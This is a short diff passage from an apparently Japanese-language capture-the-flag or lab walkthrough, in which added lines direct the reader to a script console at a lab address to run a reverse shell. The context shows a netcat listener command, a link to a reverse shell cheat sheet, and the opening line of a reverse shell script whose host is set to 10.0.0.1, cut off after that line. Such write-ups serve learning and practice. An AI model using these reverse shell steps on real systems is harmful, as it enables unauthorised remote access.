@@ -102,6 +102,8 @@ $ nc -lnvp 8000
 
 [Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがある。
 
+[http://10.129.55.24:8080/script](http://10.129.55.24:8080/script)にアクセスして、
+下記スクリプトを実行する。
 
 ```text
 String host="10.0.0.1";
